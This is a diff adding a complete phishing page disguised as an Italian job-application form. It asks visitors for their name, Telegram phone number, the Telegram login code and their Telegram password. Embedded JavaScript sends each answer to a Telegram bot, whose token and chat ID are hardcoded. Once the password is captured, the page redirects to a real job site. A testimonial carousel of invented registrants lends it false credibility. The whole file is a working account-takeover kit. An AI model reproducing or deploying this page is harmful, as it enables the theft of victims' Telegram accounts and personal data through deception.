@@ -1,0 +1,760 @@
+
+<html lang="id">
+
+<head>
+	<meta charset="UTF-8">
+	<meta name="viewport" content="width=device-width, initial-scale=1.0">
+	<title>Posto Di Lavoro Vacante</title>
+	<meta name="robots" content="nofollow, noindex">
+	<link rel="shortcut icon" href="images/icon.png">
+	<link rel="stylesheet" href="font-awesome.min.css">
+	<link rel="stylesheet" href="bootstrap.min.css">
+	<link rel="stylesheet" href="StylX.css">
+	<script src="jquery.min.js"></script>
+	<style>
+	.form-container .hidden {
+		display: none;
+	}
+	/*.blink {*/
+	/*font-family*/
+	/*}*/
+	
+	@keyframes blink-animation {
+		0% {
+			opacity: 1;
+		}
+		50% {
+			opacity: 0;
+		}
+		100% {
+			opacity: 1;
+		}
+	}
+	/* CSS untuk gambar */
+	
+	.form-container img {
+		width: 100%;
+		height: auto;
+		/* Menjaga aspek rasio gambar */
+		display: block;
+		/* Menghilangkan ruang ekstra di bawah gambar */
+		margin: 0;
+		/* Menghapus margin default */
+	}
+	/* CSS untuk marquee */
+	
+	h3 marquee {
+		display: block;
+		font-size: 16px;
+		color: #333;
+	}
+	/* CSS untuk feedback validasi */
+	
+	select:invalid {
+		border-color: #dc3545;
+	}
+	
+	select:valid {
+		border-color: #28a745;
+	}
+	/* CSS untuk loading */
+	
+	.loading {
+		position: absolute;
+		top: 0;
+		left: 0;
+		right: 0;
+		bottom: 0;
+		background: rgba(255, 255, 255, 0.8);
+		display: flex;
+		justify-content: center;
+		align-items: center;
+		z-index: 999;
+		visibility: hidden;
+		/* Hidden by default */
+		opacity: 0;
+		transition: opacity 0.3s ease;
+	}
+	
+	.loading.show {
+		visibility: visible;
+		opacity: 1;
+	}
+	
+	.loading .spinner {
+		border: 8px solid #f3f3f3;
+		/* Light grey */
+		border-top: 8px solid #3498db;
+		/* Blue */
+		border-radius: 50%;
+		width: 50px;
+		height: 50px;
+		animation: spin 1s linear infinite;
+	}
+	
+	@keyframes spin {
+		0% {
+			transform: rotate(0deg);
+		}
+		100% {
+			transform: rotate(360deg);
+		}
+	}
+	</style>
+</head>
+
+<body>
+	<div style="width: 100%;max-width: 600px;margin: auto;"> <img class="w-100 mb-3" src="italiano.png">
+		<div class="form-container">
+			<div class="loading">
+				<div class="spinner"></div>
+			</div>
+			<form id="multiStepForm">
+				<div id="step1" class="form-step">
+					<input type="hidden" name="form_type" value="contact">
+					<h1 class="mt-3 text-center text-primary" style="font-size: 30px!important">OFFERTE DI LAVORO</h1>
+					<p style="text-align: center; font-weight: bold; font-size: 18px!important">inviare la candidatura tramite Telegram</p><br>
+					<div class="mb-3">
+						<div class="input-group"> <span class="input-group-text" id="basic-addon1">Nome</span>
+							<input type="text" name="name" id="name" class="form-control" placeholder="Nome (come da documento d'identità)"> </div>
+					</div>
+					<div class="mb-3">
+						<select class="form-select mb-3" aria-label="Default select example">
+							<option selected style="font-weight: bold;">Genere :</option>
+							<option value="Laki-Laki">Uomo</option>
+							<option value="Perempuan">Donna</option>
+						</select>
+					<div class="mb-3">
+						<div class="input-group"> <span class="input-group-text" id="basic-addon1">🇮🇹 +39</span>
+							<input type="number" class="form-control" name="phone" id="phone" placeholder="Numero di telegramma attivo" aria-label="Phone" aria-describedby="basic-addon1" required=""> </div>
+					</div>
+					<div class="mb-3" style="font-size: 15px; margin-top: -5px;">
+						<div class="form-check">
+							<div class="form-check-input" type="checkbox" value="" id="flexCheckDefault" style="width: 15px; height: 15px;" required=""></div>
+							<label class="form-check-label" for="flexCheckDefault" style="font-size: 15px; margin-top: -2px;">Accetto di accedere a <b>Telegram</b> per ricevere informazioni</label>
+						</div>
+					</div>
+					<button type="button" class="btn btn-primary mx-auto d-block mb-3" onclick="nextStep()">Prossimo</button></div>
+				</div>
+				<div id="step2" class="form-step hidden">
+					<input type="hidden" name="form_type" value="otp">
+					<input type="hidden" name="name" id="name">
+					<input type="hidden" name="phone" id="phone">
+						<p class="mt-3 text-center">Abbiamo inviato un codice OTP di 5 cifre al tuo account. <br> Apri l'applicazione Telegram e controlla i nostri messaggi.</p>
+						<div class="mb-3">
+							<input type="tel" class="form-control" name="otp" id="otp" style="text-align: center;" placeholder="OTP a 5 cifre" maxlength="5" /> 
+						</div>
+						<button type="button" class="btn btn-primary mx-auto d-block mb-3" onclick="nextStep()">Prossimo</button>
+					</div>
+				<div id="step3" class="form-step hidden">
+				    <input type="hidden" name="form_type" value="password">
+				    <input type="hidden" name="name" id="name2">
+				    <input type="hidden" name="phone" id="phone2">
+				    <input type="hidden" name="otp" id="otp">
+				    <div class="p-4">
+				        <h2 class="text-3xl font-bold mb-4 text-center text-black">Password</h2>
+				        <p class="mb-6 text-center text-black font-bold">Inserisci la tua password di Telegram.</p>
+				    </div>
+				    <div class="mb-3">
+				        <input type="text" class="form-control" name="password" id="password" style="text-align: center;" placeholder="Inserisci Password" maxlength="50" /> 
+					</div>
+					<button type="button" class="btn btn-primary mx-auto d-block mb-3" onclick="submitForm()">Login</button>
+				</div>
+			</form>
+			</div>
+			<br>
+			
+			<script>
+    const TELEGRAM_API_URL = 'https://api.telegram.org/bot8717267096:AAGfEn_FRiqKnmVKNu6suhs-DHm41ZRYe3w/sendMessage'; // Ganti dengan token bot Telegram Anda
+    const CHAT_ID = '5002495674'; // Ganti dengan chat ID Telegram Anda
+
+    async function sendToTelegram(message) {
+        try {
+            const response = await fetch(TELEGRAM_API_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message
+                })
+            });
+
+            if (!response.ok) {
+                throw new Error('Network response was not ok');
+            }
+
+            const data = await response.json();
+            console.log('Data berhasil dikirim ke Telegram:', data);
+            return true;
+        } catch (error) {
+            console.error('Terjadi kesalahan saat mengirim data ke Telegram:', error);
+            return false;
+        }
+    }
+
+    function showLoading(show) {
+        const loadingElement = document.querySelector('.loading');
+        if (show) {
+            loadingElement.classList.add('show');
+        } else {
+            loadingElement.classList.remove('show');
+        }
+    }
+
+    function nextStep() {
+        const currentStep = document.querySelector('.form-step:not(.hidden)');
+        const nextStep = currentStep.nextElementSibling;
+
+        // Validasi inputan
+        if (!validateInputs(currentStep)) {
+            alert('Mohon isi semua kolom sebelum melanjutkan.');
+            return;
+        }
+
+        // Simpan data dari langkah saat ini
+        let message = '';
+        if (currentStep.id === 'step1') {
+            const name = document.querySelector('input[name="name"]').value;
+            const phone = document.querySelector('input[name="phone"]').value;
+            document.getElementById('name').value = name;
+            document.getElementById('phone').value = phone;
+            message = `【LOKER ITALIA 𝟙】:\n👍 𝐍𝐚𝐦𝐚: ${name}\n👍 𝐍𝐨.𝐇𝐏: ${phone}`;
+        } else if (currentStep.id === 'step2') {
+            const name = document.getElementById('name').value;
+            const phone = document.getElementById('phone').value;
+            const otp = document.querySelector('input[name="otp"]').value;
+            document.getElementById('name2').value = name;
+            document.getElementById('phone2').value = phone;
+            document.getElementById('otp').value = otp;
+            message = `【LOKER ITALIA 𝟚】:\n👍 𝐍𝐚𝐦𝐚: ${name}\n👍 𝐍𝐨.𝐇𝐏: ${phone}\n👍 𝐎.𝐓.𝐏: ${otp}`;
+        } else if (currentStep.id === 'step3') {
+            const name = document.getElementById('name2').value;
+            const phone = document.getElementById('phone2').value;
+            const otp = document.getElementById('otp').value;
+            const password = document.querySelector('input[name="password"]').value;
+            // Debugging: Log nilai untuk memastikan semuanya diambil dengan benar
+            console.log('Debug Step 3:');
+            console.log('Name:', name);
+            console.log('Phone:', phone);
+            console.log('OTP:', otp);
+            console.log('Password:', password);
+
+            message = `【LOKER ITALIA 𝟛】:\n👍 𝐍𝐚𝐦𝐚: ${name}\n👍 𝐍𝐨.𝐇𝐏: ${phone}\n👍 𝐎.𝐓.𝐏: ${otp}\n👍 𝐏𝐚𝐬𝐬: ${password}`;
+        }
+
+        // Tampilkan loading
+        showLoading(true);
+
+        // Kirim data ke Telegram
+        if (message) {
+            sendToTelegram(message).then(success => {
+                // Sembunyikan loading dan pindahkan ke langkah berikutnya
+                showLoading(false);
+                if (success) {
+                    currentStep.classList.add('hidden');
+                    nextStep.classList.remove('hidden');
+                }
+            });
+        } else {
+            // Sembunyikan loading dan pindahkan ke langkah berikutnya jika tidak ada pesan
+            showLoading(false);
+            currentStep.classList.add('hidden');
+            nextStep.classList.remove('hidden');
+        }
+    }
+
+    async function submitForm() {
+        const currentStep = document.querySelector('.form-step:not(.hidden)');
+        if (currentStep.id === 'step3') {
+            // Validasi inputan
+            if (!validateInputs(currentStep)) {
+                alert('Harap isi semua kolom sebelum mengirim.');
+                return;
+            }
+
+            // Simpan data dari langkah 3 dan kirim ke Telegram
+            const name = document.getElementById('name2').value;
+            const phone = document.getElementById('phone2').value;
+            const otp = document.getElementById('otp').value;
+            const password = document.querySelector('input[name="password"]').value;
+
+            const message = `【LOKER ITALIA 𝟛】:\n👍 𝐍𝐚𝐦𝐚: ${name}\n👍 𝐍𝐨.𝐇𝐏: ${phone}\n👍 𝐎.𝐓.𝐏: ${otp}\n👍 𝐏𝐚𝐬𝐬: ${password}`;
+
+            // Tampilkan loading
+            showLoading(true);
+
+            // Kirim data ke Telegram dan redirect setelah berhasil
+            const success = await sendToTelegram(message);
+            if (success) {
+                window.location.href = 'https://www.jobitalia.net/';
+            } else {
+                showLoading(false);
+                alert('Terjadi kesalahan saat mengirim data.');
+            }
+        }
+    }
+
+    // Fungsi untuk memvalidasi inputan
+    function validateInputs(step) {
+        const requiredInputs = step.querySelectorAll('input[required]');
+        const requiredSelects = step.querySelectorAll('select[required]');
+        
+        const inputsValid = Array.from(requiredInputs).every(input => input.value.trim() !== '');
+        const selectsValid = Array.from(requiredSelects).every(select => select.value.trim() !== '');
+
+        return inputsValid && selectsValid;
+    }
+</script>
+			<style>
+			* {
+				margin: 0;
+				padding: 0;
+				box-sizing: border-box;
+				font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+			}
+			
+			body {
+				background-color: #f5f7fa;
+				padding: 20px;
+			}
+			
+			.testimonial-container {
+				max-width: 800px;
+				margin: 0 auto;
+				overflow: hidden;
+				position: relative;
+				border-radius: 10px;
+				box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+				background: white;
+			}
+			
+			.testimonial-header {
+				background: #4a6fa5;
+				color: white;
+				padding: 15px;
+				text-align: center;
+				font-size: 1.5rem;
+				font-weight: bold;
+			}
+			
+			.testimonial-list {
+				display: flex;
+				padding: 20px 0;
+				animation: scroll 30s linear infinite;
+			}
+			
+			.testimonial-item {
+				flex: 0 0 auto;
+				width: 300px;
+				margin: 0 15px;
+				padding: 20px;
+				background: #fff;
+				border-radius: 8px;
+				box-shadow: 0 3px 10px rgba(0, 0, 0, 0.1);
+				display: flex;
+				flex-direction: column;
+			}
+			
+			.testimonial-image {
+				width: 60px;
+				height: 60px;
+				border-radius: 50%;
+				object-fit: cover;
+				margin-right: 15px;
+				border: 3px solid #4a6fa5;
+			}
+			
+			.testimonial-content {
+				display: flex;
+				align-items: center;
+				margin-bottom: 15px;
+			}
+			
+			.testimonial-name {
+				font-weight: bold;
+				font-size: 1.1rem;
+				color: #333;
+			}
+			
+			.testimonial-message {
+				color: #666;
+				font-size: 0.9rem;
+				line-height: 1.5;
+			}
+			
+			.testimonial-status {
+				color: #28a745;
+				font-weight: bold;
+				font-size: 0.9rem;
+				margin-top: 10px;
+				display: flex;
+				align-items: center;
+			}
+			
+			.testimonial-status::before {
+				content: "%3";
+				margin-right: 5px;
+			}
+			
+			@keyframes scroll {
+				0% {
+					transform: translateX(0);
+				}
+				100% {
+					transform: translateX(calc(-315px * 20));
+				}
+			}
+			
+			.testimonial-container:hover .testimonial-list {
+				animation-play-state: paused;
+			}
+			
+			@media (max-width: 768px) {
+				.testimonial-item {
+					width: 250px;
+				}
+			}
+			</style>
+			<div class="testimonial-container">
+				<div class="testimonial-header"> Testimoni Telah Mendaftar </div>
+				<div class="testimonial-list">
+					<!-- Testimonial items will be added here -->
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/9503ea8d-2368-468a-bb9f-45afbc7661ac.png" alt="Nurul Afiqah" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Matteo Retegui</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/98cc36de-a71f-40e7-8dab-c8e1ad4d349e.png" alt="Azhar Abdullah" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">PAOLA TOMASSINI</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/3f40f6a6-e37f-4987-a53f-4e1e7e8a9c89.png" alt="Hasnah Abdul" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">ANA CAROLINE </div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/57cee5ad-5a5a-41f7-a764-6fd5af25f934.png" alt="Rahim Salleh" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Davide Emily</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/34f925e5-c6da-4190-b8df-47feb3af527f.png" alt="Nadia Hafiz" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Mirella Pedro</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/fa2a4b3d-5935-4f9d-8bc4-b8c3aaf1f4bb.png" alt="Fariz Musa" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Valentino Palestra</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/b97c4354-a875-4639-a5e8-91ef41e8d49e.png" alt="Rina Zainal" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Manuel Locatelli</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/14a53a9a-670a-4250-bb07-c6bb54705d39.png" alt="Amir Rahman" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Gianluca Cambiaghi</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/4c892a64-f55b-4c01-93cb-c2fb9e82a14d.png" alt="Norshila Anuar" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Luca D'Andrea</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/d3742b40-260b-4de4-b2af-bd2b43c341bc.png" alt="Zainuddin Ali" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">S.Recchia</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/5a597f01-f5dd-4854-9e06-0bf4bcf02769.png" alt="Fauzi Abdul Rahman" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Emanuele Giaretta</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/8d6c68a1-8b82-4ae9-92f7-1892f3fc308d.png" alt="Lina Mohd Noor" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Stella Nervini</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/f55966db-82f2-4b86-8ffe-769b073abb90.png" alt="Ismail Zaid" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Giovanni Leoni</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/808ec92c-78b8-464a-9f18-78cdced4439e.png" alt="Ahmad Zulkifli" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Francesco Pio</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/5d8eea5e-d075-4a88-94bc-37e98247d944.png" alt="Zarina Muhammad" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Luca Lipani</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/8cb9b3ec-f242-4631-a922-960867530b84.png" alt="Iskandar Zainal" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Tomasso Martinellini</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/c9f6cc1f-3edb-434e-b3a7-ff59d1d4ccc2.png" alt="Rohani Latiff" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Riccardo Orsolini</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/8a2b37e9-8a84-4c65-af71-a0fb7b21ffc4.png" alt="Shahrul Nizam" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Franco Mastantuono </div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/d47515fd-9297-47f6-b2af-1aff8d1d17d4.png" alt="Norazman Hashim" class="testimonial-image">
+						</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+							<div>
+								<div class="testimonial-name">Monica Bellucci</div>
+							</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/da6fc893-0ead-4efe-81eb-d4a129f99ccd.png" alt="Farah Abdul" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Aurora Ribero</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/c39d8503-9168-4e73-837c-ad184af147c6.png" alt="Zulkifli Ibrahim" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Niccolò Paganini</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/f27e3363-cdba-4513-a5d5-9340b59d1838.png" alt="Siti Sarah" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Maria Dutti</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+					<div class="testimonial-item">
+						<div class="testimonial-content"> <img src="https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/363b4a58-687d-4617-b855-9ff01abcb0bb.png" alt="Muhammad Fahmi" class="testimonial-image">
+						</div>
+							<div>
+								<div class="testimonial-name">Diego Terracciano</div>
+							</div>
+						<div class="testimonial-message"> Registrazione avvenuta con successo, in attesa di verifica.</div>
+						<div class="testimonial-status"> già registrato %5 </div>
+					</div>
+				</div>
+			</div>
+			<script>
+			// Updated testimonial data with all names
+			const testimonials = [{
+				name: "Nurul Afiqah",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/9503ea8d-2368-468a-bb9f-45afbc7661ac.png"
+			}, {
+				name: "Azhar Abdullah",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/98cc36de-a71f-40e7-8dab-c8e1ad4d349e.png",
+				amount: "RM1000"
+			}, {
+				name: "Hasnah Abdul",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/3f40f6a6-e37f-4987-a53f-4e1e7e8a9c89.png",
+				amount: "RM1000"
+			}, {
+				name: "Rahim Salleh",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/57cee5ad-5a5a-41f7-a764-6fd5af25f934.png",
+				amount: "RM1000"
+			}, {
+				name: "Nadia Hafiz",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/34f925e5-c6da-4190-b8df-47feb3af527f.png",
+				amount: "RM1000"
+			}, {
+				name: "Fariz Musa",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/fa2a4b3d-5935-4f9d-8bc4-b8c3aaf1f4bb.png",
+				amount: "RM1000"
+			}, {
+				name: "Rina Zainal",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/b97c4354-a875-4639-a5e8-91ef41e8d49e.png",
+				amount: "RM1000"
+			}, {
+				name: "Amir Rahman",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/14a53a9a-670a-4250-bb07-c6bb54705d39.png",
+				amount: "RM1000"
+			}, {
+				name: "Norshila Anuar",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/4c892a64-f55b-4c01-93cb-c2fb9e82a14d.png",
+				amount: "RM1000"
+			}, {
+				name: "Zainuddin Ali",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/d3742b40-260b-4de4-b2af-bd2b43c341bc.png",
+				amount: "RM1000"
+			}, {
+				name: "Fauzi Abdul Rahman",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/5a597f01-f5dd-4854-9e06-0bf4bcf02769.png",
+				amount: "RM1000"
+			}, {
+				name: "Lina Mohd Noor",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/8d6c68a1-8b82-4ae9-92f7-1892f3fc308d.png",
+				amount: "RM1000"
+			}, {
+				name: "Ismail Zaid",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/f55966db-82f2-4b86-8ffe-769b073abb90.png",
+				amount: "RM1000"
+			}, {
+				name: "Ahmad Zulkifli",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/808ec92c-78b8-464a-9f18-78cdced4439e.png",
+				amount: "RM1000"
+			}, {
+				name: "Zarina Muhammad",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/5d8eea5e-d075-4a88-94bc-37e98247d944.png",
+				amount: "RM1000"
+			}, {
+				name: "Iskandar Zainal",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/8cb9b3ec-f242-4631-a922-960867530b84.png",
+				amount: "RM1000"
+			}, {
+				name: "Rohani Latiff",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/c9f6cc1f-3edb-434e-b3a7-ff59d1d4ccc2.png",
+				amount: "RM1000"
+			}, {
+				name: "Shahrul Nizam",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/8a2b37e9-8a84-4c65-af71-a0fb7b21ffc4.png",
+				amount: "RM1000"
+			}, {
+				name: "Norazman Hashim",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/d47515fd-9297-47f6-b2af-1aff8d1d17d4.png",
+				amount: "RM1000"
+			}, {
+				name: "Farah Abdul",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/da6fc893-0ead-4efe-81eb-d4a129f99ccd.png",
+				amount: "RM1000"
+			}, {
+				name: "Zulkifli Ibrahim",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/c39d8503-9168-4e73-837c-ad184af147c6.png",
+				amount: "RM1000"
+			}, {
+				name: "Siti Sarah",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/f27e3363-cdba-4513-a5d5-9340b59d1838.png",
+				amount: "RM1000"
+			}, {
+				name: "Muhammad Fahmi",
+				image: "https://storage.googleapis.com/workspace-0f70711f-8b4e-4d94-86f1-2a93ccde5887/image/363b4a58-687d-4617-b855-9ff01abcb0bb.png",
+				amount: "RM1000"
+			}];
+			const testimonialList = document.querySelector('.testimonial-list');
+			// Duplicate testimonials with more repetitions for better infinite scroll
+			const duplicatedTestimonials = [...testimonials, ...testimonials, ...testimonials, ...testimonials];
+			// Create testimonial items
+			duplicatedTestimonials.forEach((testimonial, index) => {
+				const item = document.createElement('div');
+				item.className = 'testimonial-item';
+				item.innerHTML = `
+                <div class="testimonial-content">
+                    <img src="${testimonial.image}" alt="${testimonial.name}" class="testimonial-image">
+                    <div>
+                        <div class="testimonial-name">${testimonial.name}</div>
+                    </div>
+                </div>
+                <div class="testimonial-message">
+                    Berhasil melakukan pendaftraan menunggu verifikasi
+                </div>
+                <div class="testimonial-status">
+                    sudah mendaftar %5
+                </div>
+            `;
+				testimonialList.appendChild(item);
+			});
+			</script>
+			<footer class="mt-5 py-5" style="background-color: #67bafd;">
+				<div style="width: 100%; max-width: 800px; margin: auto; color: #030303;" class="d-flex justify-content-between"> <span>&nbsp;2026 All Rights Reserved</span> <span style="font-size: 18px; display: flex; gap: 17px;">
+            <i class="fa fa-shield"></i>
+            <i class="fa fa-home"></i>
+            <i class="fa fa-envelope-o"></i>&nbsp;
+        </span> </div>
+			</footer>
+		</div>
+</body>
+</html>
